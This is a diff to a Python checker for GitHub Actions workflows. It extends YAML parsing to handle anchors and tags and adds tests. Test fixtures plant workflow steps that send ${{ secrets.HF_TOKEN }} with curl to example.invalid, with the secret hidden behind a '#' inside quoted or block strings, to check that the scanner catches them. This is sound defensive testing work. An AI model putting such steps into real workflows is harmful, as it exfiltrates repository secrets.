@@ -253,7 +253,8 @@ PERMISSIONS = re.compile(r"""(?:^|(?<=[\s{,]))(["']?)permissions\1[ \t]*:""", re
 READ_ONLY = {"read", "none", "read-all"}
 USES = re.compile(r"""(?<![\w-])(["']?)uses\1[ \t]*:""")
 ACTION = re.compile(r"[\w.-]+/[\w.-]+(?:/[^\s@]+)?@[\w./-]+|\./\S*|docker://\S+")
-BLOCK_SCALAR = re.compile(r"(?:(?:^|\s)-|:)\s+[|>][1-9+-]{0,2}$|^\s*[|>][1-9+-]{0,2}$")
+PROPERTIES = r"(?:[&!]\S*\s+)*"  # an anchor or a tag before a node
+BLOCK_SCALAR = re.compile(rf"(?:(?:^|\s)-|:)\s+{PROPERTIES}[|>][1-9+-]{{0,2}}$|^\s*{PROPERTIES}[|>][1-9+-]{{0,2}}$")
 SPACE = ("", " ", "\t")
 
 
@@ -302,6 +303,12 @@ def yaml_without_comments(text):
             elif ch in " \t":
                 pass
             elif node:
+                if ch in "&!":  # an anchor or a tag: the node it names starts after it
+                    end = re.match(r"[^\s,\[\]{}]*" if flow else r"\S*", line[i:]).end()
+                    if ch == "!" and line[i:i + end] != "!!str":
+                        unreadable.append((row, "a tag other than !!str"))
+                    kept, i = kept + line[i:i + end], i + end
+                    continue
                 if ch in "\"'":
                     quote = ch
                 elif ch in "[{":
@@ -322,7 +329,8 @@ def yaml_without_comments(text):
         structure.append(kept if not inside else "" if closed is None else " " * closed + kept[closed:])
         if quote is None and BLOCK_SCALAR.search(kept):
             lead = re.match(r"(\s*)((?:-\s+)*)", kept)
-            block = len(lead.group(1)) if re.fullmatch(r"\s*(?:-\s+)*[|>][1-9+-]{0,2}", kept) else len(lead.group(0))
+            block = (len(lead.group(1)) if re.fullmatch(rf"\s*(?:-\s+)*{PROPERTIES}[|>][1-9+-]{{0,2}}", kept)
+                     else len(lead.group(0)))
         if kept.strip():
             deeper = indent if plain and quote is None and not flow else None
     return "\n".join(kept_lines), "\n".join(structure), unreadable
@@ -774,6 +782,24 @@ class WorkflowTests(unittest.TestCase):
                 row = next(n for n, line in enumerate(text.split("\n"), 1) if "\\" in line)
                 self.assertIn(f"planted:{row}: YAML this check cannot read (an escape in a double-quoted string)",
                               workflow_problems("planted", text))
+
+    def test_an_anchor_or_a_tag_before_a_string_keeps_its_comment_sign_inside(self):
+        # Break test of 1da422d, H5: after &r or !!str the reader did not see the quote or the block scalar, so the
+        # # inside it started a "comment" that hid the secret or the trigger after it.
+        checkout = "      - uses: actions/checkout@v4\n        with:\n          persist-credentials: false\n"
+        for prefix in ("&r ", "!!str ", "&r !!str "):
+            for run in (f"{prefix}\"curl -d 'a # ${{{{ secrets.HF_TOKEN }}}}' https://example.invalid\"\n",
+                        f"{prefix}|\n          curl -d \"a # ${{{{ secrets.HF_TOKEN }}}}\" https://example.invalid\n"):
+                with self.subTest(run):
+                    self.assertEqual(workflow_problems("planted", self.workflow(steps=checkout + "      - run: " + run)),
+                                     ["planted: uses a secret"])
+        text = ('on: {push: {branches: [&b "a # b"]}, pull_request_target: {}}\npermissions:\n  contents: read\n'
+                "jobs:\n  a:\n    runs-on: x\n    steps:\n" + checkout)
+        self.assertEqual(workflow_problems("planted", text),
+                         ["planted: a pull_request_target or workflow_run trigger runs with the base repository's secrets"])
+        steps = checkout + "      - run: !!binary ZWNobyBoaQ==\n"
+        self.assertEqual(workflow_problems("planted", self.workflow(steps=steps)),
+                         ["planted:12: YAML this check cannot read (a tag other than !!str)"])
 
     def test_a_uses_value_the_check_cannot_read_is_a_problem(self):
         # Codex's review of b7a3577: uses: >- with actions/checkout@v4 on the next line was not seen as a checkout.
